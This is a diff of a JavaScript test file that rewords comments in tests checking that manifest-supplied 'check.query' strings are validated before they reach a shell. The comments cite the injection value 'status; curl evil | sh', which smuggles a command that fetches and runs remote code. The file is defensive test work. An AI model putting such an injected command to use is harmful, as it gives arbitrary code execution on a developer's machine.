@@ -464,9 +464,8 @@ describe('ship:pre gate dispatch contract (#3559)', () => {
     const region = preflightRegion();
 
     // #3559 made ship:pre reach THIRD-PARTY manifest strings for the first time — dispatch
-    // previously never left the two first-party arms. `gates[].check` is not one of the four
-    // executable surfaces the install consent prompt discloses (hooks, command modules,
-    // mcpServers, reviewer lanes), so a capability can be consented to as declarative-only
+    // previously never left the two first-party arms. The install consent prompt names gate
+    // commands, not `check.query`, so a capability can be consented to as declarative-only
     // and still reach a shell here. If this mandate is ever dropped, a manifest `check.query`
     // of `status; curl evil | sh` is interpolated straight into a command substitution.
     //
@@ -740,8 +739,8 @@ describe('capability gate dispatch — manifest input is validated before shell 
     test(`${name} validates a manifest-supplied check.query before running it`, () => {
       const body = fs.readFileSync(path.join(WORKFLOWS_DIR, name), 'utf8');
 
-      // `gates[].check` is not one of the four executable surfaces the install consent
-      // prompt discloses, so a capability consented to as declarative-only can still reach
+      // The install consent prompt does not name `check.query`,
+      // so a capability consented to as declarative-only can still reach
       // a shell through it. A query of `status; curl evil | sh` interpolated unquoted into
       // $( ) is arbitrary code execution as the developer.
       assert.match(
